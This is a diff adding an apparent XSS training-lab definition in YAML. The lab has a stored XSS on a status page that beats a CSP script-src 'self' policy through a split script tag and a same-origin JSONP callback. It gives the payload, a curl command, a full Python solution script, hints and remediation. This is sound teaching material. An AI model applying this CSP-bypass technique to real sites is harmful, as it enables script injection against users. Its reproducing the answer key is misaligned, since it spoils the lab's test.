@@ -1,0 +1,219 @@
+id: rest-status-csp-callback
+order: 58
+title: A status page CSP and a callback the old API still honours
+category: rest-api
+technique: context
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: very-hard
+summary: Incidents opened through the REST API appear on the public status page, which has a strict Content-Security-Policy of its own.
+description: |
+  Anyone can open an **incident** through the REST API; open incidents and their latest update are listed on the
+  public **status page**. Updates may carry basic formatting. The API filters them when they are saved, and the
+  status page is the one page of NexaConnect that sends its own **Content-Security-Policy**.
+
+  Read the policy before you write a payload: what may run on that page?
+
+  Make script run when **Priya Shah** opens the status page (`/status`).
+application:
+  feature: System status page (incidents)
+  route: /status
+  method: POST /api/v2/incidents (store) → GET /status (render, CSP script-src 'self')
+vulnerable_input:
+  source: JSON body of POST /api/v2/incidents
+  name: update
+output_context: HTML element content under Content-Security-Policy script-src 'self' (a same-origin <script src> runs)
+sink: status.ejs — <div class="update"><%- i.updateHtml %></div>
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-1021
+    name: Improper Restriction of Rendered UI Layers or Frames
+  - id: CWE-182
+    name: Collapse of Data into Unsafe Value
+learning_objectives:
+- Read a Content-Security-Policy and work out what it still allows.
+- Find a same-origin endpoint that returns script whose content you influence (JSONP).
+- Beat a filter that removes a tag once instead of parsing.
+prerequisites:
+- Completed "Stored XSS in a JavaScript string inside an event-handler attribute".
+- Completed "Script-block XSS through an encoded pagination cursor".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /status.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/status$
+  victim_steps:
+  - login: victim
+  - goto: /status
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-status-csp-callback). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-status-csp-callback", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/routes/status.js
+  region: lab:rest-status-csp-callback
+  vulnerable: The update is filtered once on save (script tags, handlers, script URLs) and printed raw, relying on the page's CSP.
+  secure: The update is sanitised with the shared rich-text policy at output; the CSP stays as defence in depth.
+  secure_reference: services/app/src/routes/status.js (#region lab:rest-status-csp-callback, secure branch)
+  data_flow:
+  - 'Source: POST /api/v2/incidents {"update": "…<scr<script>ipt src=…>…"}'
+  - 'Filter: filterIncidentUpdate removes <script…> tags in one pass — removing the inner tag joins the outer one'
+  - 'Storage: incidents.update_html = <script src="/api/v1/status.js?callback=alert"></script>'
+  - 'Sink: GET /status prints updateHtml raw; CSP script-src ''self'' allows /api/v1/status.js, which calls the callback'
+  root_cause: |
+    The page trusted a single-pass tag filter plus its CSP. The CSP allowed every same-origin script, and the
+    deprecated v1 badge script calls whatever function name the caller passes: a script gadget on the allowed origin.
+  remediation: |
+    Sanitise rich text with a real HTML sanitiser at output. Remove JSONP endpoints (or restrict callbacks to a fixed
+    list) and use nonces or hashes in script-src instead of 'self'.
+hints:
+- Look at the status page response headers. What does the policy allow as script?
+- The status page itself tells other sites how to embed the status badge. What does that script do with its query string?
+- The update filter removes tags it recognises. What is left after it removes one from the middle of another?
+solution:
+  payload: <p>Logins to the carrier portal are slow.</p><scr<script>ipt src="/api/v1/status.js?callback=alert"></scr<script>ipt>
+  walkthrough: |
+    1. `GET /status` answers `Content-Security-Policy: default-src 'self'; script-src 'self'; …`: no inline script,
+       no handlers, only scripts from NexaConnect itself.
+    2. The page's "Status badge" section embeds `/api/v1/status.js?callback=renderStatus`. The deprecated v1 script
+       answers `/**/ renderStatus({…});` and accepts any callback made of letters, digits, `_`, `$` and `.`:
+       `/api/v1/status.js?callback=alert` is a same-origin script that calls `alert`.
+    3. The incident filter removes `<script…>` tags in one pass. Split a script tag around another one:
+       ```
+       curl -X POST http://localhost:8280/api/v2/incidents -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" \
+         -d '{"title":"Slow carrier portal logins","component":"Carrier portal","severity":"minor","update":"<p>Logins to the carrier portal are slow.</p><scr<script>ipt src=\\"/api/v1/status.js?callback=alert\\"></scr<script>ipt>"}'
+       ```
+       The stored `update` ends with `<script src="/api/v1/status.js?callback=alert"></script>`.
+    4. Open `/status`: the CSP allows the script, which calls `alert({…})`. Run the victim simulation.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A status page CSP and a callback the old API still honours: solution script."""
+    LAB = 'rest-status-csp-callback'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+    _, headers, _, _ = alex.send('GET', '/status')
+    step('The status page policy: ' + headers['Content-Security-Policy'])
+
+    step('Same-origin script that runs a caller-chosen function: the v1 status badge.')
+    _, _, text, _ = alex.send('GET', '/api/v1/status.js?callback=alert')
+    print('  ', text[:80])
+
+    step('The update filter removes <script> tags once, without looking again: split the tag around one it removes.')
+    update = ('<p>Logins to the carrier portal are slow.</p>'
+              '<scr<script>ipt src="/api/v1/status.js?callback=alert"></scr<script>ipt>')
+    status, _, body = alex.json('POST', '/api/v2/incidents', {'title': 'Slow carrier portal logins', 'component': 'Carrier portal',
+                                                             'severity': 'minor', 'update': update})
+    print('  ', status, 'stored update:', body['data']['update'])
+
+    step('Priya opens the status page.')
+    sys.exit(0 if run_victim() else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /dashboard
+  - api:
+      method: POST
+      path: /api/v2/incidents
+      json:
+        title: Slow carrier portal logins
+        component: Carrier portal
+        severity: minor
+        update: <p>Logins to the carrier portal are slow.</p><scr<script>ipt src="/api/v1/status.js?callback=alert"></scr<script>ipt>
